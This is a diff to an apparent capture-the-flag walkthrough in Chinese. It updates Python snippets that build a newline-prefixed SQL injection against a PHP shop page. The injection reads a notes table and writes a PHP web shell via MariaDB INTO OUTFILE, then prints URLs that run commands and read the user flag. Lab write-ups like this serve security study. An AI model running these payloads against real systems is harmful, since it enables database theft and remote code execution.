@@ -86,7 +86,7 @@ PHP ZipArchive 的条目数量和文件扩展名检查并不等于对解压后�
 ~~~python
 from urllib.parse import urlencode
 
-value = "\\n100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1"
+value = chr(10) + "100' UNION SELECT 1,(SELECT note FROM internal_notes WHERE id=1),3,4,5,6,7,8-- -1"
 print("http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "id": value}))
 ~~~
 
@@ -123,8 +123,14 @@ print("http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "i
 ~~~python
 php = '<?php if(isset($_GET["cmd"])) system($_GET["cmd"]); ?>'
 payload_hex = php.encode().hex()
-path = "/dev/shm/zipping-" + "<random>" + ".php"
-sql = "\\n100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
+import secrets
+from urllib.parse import urlencode
+
+path = "/dev/shm/zipping-" + secrets.token_hex(5) + ".php"
+sql = chr(10) + "100' UNION SELECT 0x" + payload_hex + ",2,3,4,5,6,7,8 INTO OUTFILE '" + path + "'-- -1"
+print("SQL URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": "product", "id": sql}))
+print("Execution URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": path[:-4], "cmd": "id"}))
+print("Flag URL: http://TARGET_IP:8080/shop/index.php?" + urlencode({"page": path[:-4], "cmd": "cat /home/rektsu/user.txt"}))
 ~~~
 
 将 sql 放入 id 参数，并保留开头的换行。该查询会通过 MariaDB SELECT ... INTO OUTFILE 写入一个新的 PHP 文件。文件必须使用一个尚不存在的随机名称，避免 OUTFILE 因目标文件已存在而失败。
